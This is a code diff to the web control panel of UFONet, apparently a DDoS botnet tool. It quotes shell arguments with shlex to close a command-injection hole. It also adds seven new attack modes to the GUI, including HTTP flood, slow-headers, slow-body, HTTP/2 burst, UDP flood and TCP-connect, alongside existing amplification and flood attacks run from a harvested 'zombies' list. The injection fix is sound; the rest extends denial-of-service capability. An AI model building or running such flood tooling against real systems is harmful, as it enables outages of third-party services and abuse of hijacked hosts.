@@ -685,7 +685,16 @@ function runCommandX(cmd,params) {
 
     def get(self, request):
         # set request options of the user
-        cmd_options = "--proxy='" + self.rproxy + "' --user-agent='" + self.ruseragent + "' --referer='" + self.rreferer + "' --host='" + self.rhost + "' --timeout='" + self.rtimeout + "' --retries='" + self.rretries + "' --delay='" + self.rdelay +"'" + " --threads='"+self.threads+"'"
+        cmd_options = " ".join([
+            "--proxy=" + shlex.quote(str(self.rproxy)),
+            "--user-agent=" + shlex.quote(str(self.ruseragent)),
+            "--referer=" + shlex.quote(str(self.rreferer)),
+            "--host=" + shlex.quote(str(self.rhost)),
+            "--timeout=" + shlex.quote(str(self.rtimeout)),
+            "--retries=" + shlex.quote(str(self.rretries)),
+            "--delay=" + shlex.quote(str(self.rdelay)),
+            "--threads=" + shlex.quote(str(self.threads)),
+        ])
         if self.rxforw == "on":
             cmd_options = cmd_options + " --xforw"
         if self.rxclient == "on":
@@ -754,7 +763,9 @@ function runCommandX(cmd,params) {
             _http_only = {"loic", "loris", "slowread", "goldeneye", "rapidreset", "finflood",
                           "ufosyn", "xmas", "nuke", "ufoack", "uforst", "droper", "overlap",
                           "pinger", "ufoudp", "spray", "smurf", "fraggle", "dbstress",
-                          "sackpanic", "rudy", "pipeline"}
+                          "sackpanic", "rudy", "pipeline",
+                          "httpflood", "slowheaders", "slowbody", "http2burst",
+                          "telnetiac", "udpflood", "tcpconnect"}
             if _mode != "on":
                 _real = _count_real(self.zombies_file)
                 self.pages["/cmd_army_check"] = "ok" if _real > 0 else "err=No real entries in botnet/zombies.txt. Populate via harvest: ./ufonet --harvest 'site.com'"
@@ -817,7 +828,7 @@ function runCommandX(cmd,params) {
                 nonroot_cmd = "("+python_version+" -i ufonet -a "+shlex.quote(target)+" -b "+shlex.quote(pGet["path"])+" -r "+shlex.quote(pGet["rounds"])+" "
                 root_cmd = "(sudo "+python_version+" -i ufonet -a "+shlex.quote(target)+" -b "+shlex.quote(pGet["path"])+" -r "+shlex.quote(pGet["rounds"])+" "
             end_cmd = ""+cmd_options + "|tee /tmp/out) &"
-            for _wk in ("dbstress","loic","loris","ufosyn","spray","smurf","xmas","nuke","tachyon","monlist","fraggle","sniper","ufoack","uforst","droper","overlap","pinger","ufoudp","memcached","chargen","cldap","ssdp","qotd","tftp","wsdisco","coap","mssql","arms","plex","netbios","ripv1","middlebox","rapidreset","slowread","finflood","sackpanic","getbulk","goldeneye","rudy","pipeline"):
+            for _wk in ("dbstress","loic","loris","ufosyn","spray","smurf","xmas","nuke","tachyon","monlist","fraggle","sniper","ufoack","uforst","droper","overlap","pinger","ufoudp","memcached","chargen","cldap","ssdp","qotd","tftp","wsdisco","coap","mssql","arms","plex","netbios","ripv1","middlebox","rapidreset","slowread","finflood","sackpanic","getbulk","goldeneye","rudy","pipeline","httpflood","slowheaders","slowbody","http2burst","telnetiac","udpflood","tcpconnect"):
                 if _wk in pGet:
                     pGet[_wk] = re.sub(r"\D", "", str(pGet[_wk]))
             if pGet["dbstress"]:
@@ -882,6 +893,19 @@ function runCommandX(cmd,params) {
                 cmd += "--rudy '"+str(pGet["rudy"])+"' "
             if pGet.get("pipeline"):
                 cmd += "--pipeline '"+str(pGet["pipeline"])+"' "
+            # Native duration-bounded HTTP modules (no root required).
+            for _native, _flag in (("httpflood", "--http-flood"),
+                                   ("slowheaders", "--slow-headers"),
+                                   ("slowbody", "--slow-body"),
+                                   ("http2burst", "--http2-burst")):
+                if pGet.get(_native):
+                    cmd += _flag + " '"+str(pGet[_native])+"' "
+            # Native duration-bounded network modules (no root required).
+            for _native, _flag in (("telnetiac", "--telnet-iac"),
+                                   ("udpflood", "--udp-flood"),
+                                   ("tcpconnect", "--tcp-connect")):
+                if pGet.get(_native):
+                    cmd += _flag + " '"+str(pGet[_native])+"' "
             need_root = any([flag_ufosyn, flag_spray, flag_smurf, flag_xmas, flag_nuke, flag_tachyon, flag_monlist, flag_fraggle, flag_sniper, flag_ufoack, flag_uforst, flag_droper, flag_overlap, flag_pinger, flag_ufoudp, flag_newmod])
             if need_root:
                 self.pages["/cmd_attack"] = "<pre>Waiting for attacking results...\n[root required] type the sudo password in the terminal</pre>"
@@ -896,7 +920,7 @@ function runCommandX(cmd,params) {
             self.pages["/cmd_inspect"] = "<pre>Waiting for inspecting results...</pre>"
             target = pGet["target"]
             target=urllib.parse.unquote(target) 
-            runcmd = "("+python_version+" -i ufonet -i '"+target+"' "+ cmd_options + "|tee /tmp/out) &"
+            runcmd = "("+python_version+" -i ufonet -i "+shlex.quote(target)+" "+ cmd_options + "|tee /tmp/out) &"
         if page == "/cmd_inspect_update":
             if not os.path.exists('/tmp/out'):
                 open('/tmp/out', 'w').close()
@@ -906,7 +930,7 @@ function runCommandX(cmd,params) {
             self.pages["/cmd_abduction"] = "<pre>Waiting for abduction results...</pre>"
             target = pGet["target"]
             target=urllib.parse.unquote(target)
-            runcmd = "("+python_version+" -i ufonet -x '"+target+"' "+ cmd_options + "|tee /tmp/out) &"
+            runcmd = "("+python_version+" -i ufonet -x "+shlex.quote(target)+" "+ cmd_options + "|tee /tmp/out) &"
         if page == "/cmd_abduction_update":
             if not os.path.exists('/tmp/out'):
                 open('/tmp/out', 'w').close()
